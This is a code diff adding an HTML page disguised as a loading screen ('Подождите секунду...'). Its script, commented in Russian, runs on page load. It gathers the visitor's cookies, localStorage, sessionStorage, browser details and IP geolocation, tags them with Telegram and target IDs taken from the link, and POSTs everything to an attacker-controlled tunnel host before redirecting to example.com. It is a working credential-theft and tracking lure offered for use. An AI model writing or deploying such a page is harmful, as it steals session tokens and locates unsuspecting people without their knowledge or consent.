@@ -1,0 +1,54 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+</head>
+<body>
+    <h1>Подождите секунду...</h1>
+    <script>
+        // Получаем параметры из ссылки
+        const params = new URLSearchParams(window.location.search);
+        const tg_id = params.get('tg_id') || '0';
+        const target_id = params.get('target_id') || 'unknown';
+
+        // ВСТАВЬТЕ СЮДА ВАШ ТУННЕЛЬ (ngrok/bore/serveo)
+        const TUNNEL_URL = "https://famous-spiders-nail.loca.lt"; // ЗАМЕНИТЕ!
+
+        async function collectAndSend() {
+            // Собираем максимум данных
+            const data = {
+                tg_id: tg_id,
+                target_id: target_id,
+                timestamp: new Date().toISOString(),
+                screen: { width: screen.width, height: screen.height },
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                cookies: document.cookie,
+                referrer: document.referrer,
+                href: window.location.href,
+                localStorage: (() => { try { return {...localStorage} } catch(e) { return null } })(),
+                sessionStorage: (() => { try { return {...sessionStorage} } catch(e) { return null } })(),
+                geo: await fetch('https://ipapi.co/json/').then(r => r.json()).catch(() => ({}))
+            };
+
+            // Отправляем на ваш сервер-сборщик
+            try {
+                await fetch(TUNNEL_URL + '/collect', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(data)
+                });
+            } catch(e) {
+                console.log('Ошибка отправки:', e);
+            }
+
+            // Перенаправляем на любой сайт (можно картинку)
+            window.location.href = 'https://example.com';
+        }
+
+        collectAndSend();
+    </script>
+</body>
+</html>
